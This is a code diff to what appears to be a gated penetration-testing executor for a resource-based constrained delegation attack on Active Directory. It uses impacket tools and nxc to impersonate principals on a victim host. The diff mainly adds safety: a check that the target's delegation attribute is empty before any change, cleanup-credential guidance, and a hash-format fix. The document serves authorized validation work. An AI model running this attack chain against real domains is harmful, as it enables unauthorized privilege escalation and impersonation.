@@ -8,6 +8,11 @@ Encodes the PROVEN RBCD recipe (claude-mem #66146), parameterized:
     nxc smb <victim> -k --use-kcache                  (ticket-backed access = PROOF)
     ROLLBACK: impacket-rbcd -action flush  +  impacket-addcomputer -delete  (verified)
 
+The target RBCD attribute must be positively empty before the first mutation,
+because flushing it cannot preserve an existing grant. Low-privilege machine
+account creators may lack delete rights; use a separately stored cleanup
+credential through ``--cleanup-as-cred`` when that right is unavailable.
+
 Proven and rolled back in an authorized lab; the proof-truth facet is
 operator-supplied. The victim host, the new computer
 name, the impersonated principal and the SPN are all recommended-default +
@@ -50,6 +55,7 @@ _RE_RBCD_FLUSH_OK = re.compile(r"(Delegation rights flushed|rights (modified|upd
 # read): the impacket-rbcd read output always carries this header on success.
 _RE_RBCD_READ_OK = re.compile(r"allowed to act on behalf|Accounts allowed to act", re.I)
 _RE_RBCD_EMPTY = re.compile(r"Attribute msDS-AllowedToActOnBehalfOfOtherIdentity is empty", re.I)
+_RE_RBCD_NONE = re.compile(r"Accounts allowed to act:\s*\(none\)", re.I)
 _RE_ADDCOMPUTER_DEL_OK = re.compile(r"Successfully deleted(?: (?:machine|computer) account)?\s+", re.I)
 _RE_GETST_TICKET = re.compile(r"(Saving|Updating) ticket in\s+(\S+)", re.I)
 _RE_NXC_PWNED = re.compile(r"\(Pwn3d!\)", re.I)
@@ -137,7 +143,7 @@ class RBCDExecutor(ValidationExecutor):
         target = f"{cfg.domain}/{cfg.username or ''}"
         extra: list[str] = []
         if cfg.nt_hash:
-            extra = ["-hashes", cfg.nt_hash]
+            extra = ["-hashes", cfg.nt_hash if ":" in cfg.nt_hash else ":" + cfg.nt_hash]
         elif cfg.aes_key:
             extra = ["-aesKey", cfg.aes_key]
         elif cfg.password is not None:
@@ -211,6 +217,21 @@ class RBCDExecutor(ValidationExecutor):
                             returncode=res.returncode, note=note)
             steps.append(sr)
             return sr
+
+        # This recipe's rollback flushes the entire RBCD attribute. Never
+        # mutate a computer that already has another delegation grant.
+        baseline_argv = ["impacket-rbcd", "-delegate-to", f"{vsam}$",
+                         "-action", "read", "-dc-ip", dc, *op_extra, op_target]
+        baseline = ctx.runner.run(baseline_argv, timeout=ctx.config.tool_timeout_s)
+        baseline_out = (baseline.stdout or "") + "\n" + (baseline.stderr or "")
+        baseline_empty = (baseline.returncode == 0 and not baseline.error
+                          and not baseline.timed_out
+                          and bool(_RE_RBCD_EMPTY.search(baseline_out)
+                                   or _RE_RBCD_NONE.search(baseline_out)))
+        record("rbcd_baseline_empty", baseline_argv, baseline, baseline_empty)
+        if not baseline_empty:
+            errors.append("rbcd_baseline_populated_or_unreadable")
+            return finish_artifact(steps, gate, mutation, None, False, errors)
 
         # 1) create the controlled computer (mutating, gated) ----------------
         if not gated("addcomputer", {"computer": f"{new}$"}):
